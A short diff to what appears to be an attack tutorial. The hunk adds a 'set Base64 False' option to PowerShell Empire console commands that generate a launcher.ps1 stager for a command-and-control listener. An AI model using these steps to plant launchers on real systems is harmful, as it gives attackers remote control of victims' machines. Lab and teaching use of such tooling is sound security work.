@@ -28,6 +28,7 @@ To shorten the attack, startup Empire and create a launcher. After the launcher 
 ```
 (Empire) > usestager launcher
 (Empire: stager/launcher) > set Listener 1
+(Empire: stager/launcher) > set Base64 False
 (Empire: stager/launcher) > set OutFile launcher.ps1
 (Empire: stager/launcher) > generate
 
